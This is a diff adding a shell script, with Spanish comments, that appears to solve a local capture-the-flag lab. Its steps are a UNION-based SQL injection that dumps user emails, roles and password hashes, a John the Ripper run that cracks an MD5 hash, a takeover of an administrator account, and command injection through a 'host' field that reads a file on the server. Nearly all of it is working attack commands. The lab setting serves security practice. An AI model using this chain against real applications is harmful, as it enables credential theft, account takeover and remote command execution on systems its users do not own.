@@ -1,0 +1,48 @@
+
+
+PHPSESSION="fcc9b6d01b06c216b38dd9dba38aa929"
+
+# equivalencias: 
+ {"id": "id", "codigo_clave":"correo", "titulo":"clave", 
+ 	"detalle":"rol", "creado_en":"es_legacy"}
+
+# obtener los datos
+curl -L -b "PHPSESSID=$PHPSESSION" -G "http://localhost:8080/api/reportes.php" \
+	--data-urlencode "buscar=%') UNION SELECT id, correo, clave, rol, es_legacy FROM usuarios -- hola" \
+	| jq -rc '.data[] | select(.detalle=="usuario" or .detalle=="administrador" or .detalle=="soporte") | "\(.codigo_clave):\(.titulo)"' > hash_usuario.txt
+
+
+# obtener solo los hashes
+cat hash_usuario.txt | awk -F':' '{print $2}' > hashes.txt
+
+# separar los hashes en dos archivos: hash_bcrypt.txt y hash_md5.txt (habrán 8 en la primera y 1 en la segunda)
+
+# usar john the ripper para descubrir la contraseña detrás del md5
+sudo john --pot=./resultados_john.pot --format=raw-md5 \ 
+	--wordlist=wordlist.txt --rules --mask='?w?d?d?d?d!' hash_md5.txt
+
+# limpiar el resultado
+sudo john --pot=./resultados_john.pot --format=raw-md5 --show hash_md5.txt | awk -F':' 'NF >= 2 {print $2}' > clean_passwd.txt
+sudo cat clean_passwd.txt
+
+# usar cuenta de soporte y restablecer la cuenta de mariana rios (administrador)
+
+# usar la cuenta de mariana rios para hacer un post de comprobación al endpoint de admin.php
+PHPSESSID3="tu_cookie_de_sesion_admin"
+curl -s -X POST \
+  -b "PHPSESSID=$PHPSESSID3" \
+  -H "X-CSRF-Token: bef05a88b9e9c1c184ea2aabfa862fe9bda09bdfb6983696b740648cd10da2b9" \
+  -H "Content-Type: application/json" \
+  -d '{"accion":"diagnostico","host":"127.0.0.1"}' \
+  http://localhost:8080/api/admin.php
+
+# comprobando el funcionamiento, accedemos a los registros internos
+curl -s -X POST \
+  -b "PHPSESSID=PHPSESSID3" \
+  -H "X-CSRF-Token: bef05a88b9e9c1c184ea2aabfa862fe9bda09bdfb6983696b740648cd10da2b9" \
+  -H "Content-Type: application/json" \
+  -d '{"accion":"diagnostico","host":"127.0.0.1; cat /var/lib/inside_lab/evidencia_final.txt"}' \
+  http://localhost:8080/api/admin.php
+
+# conclusion: insipido y soporifero :(
+
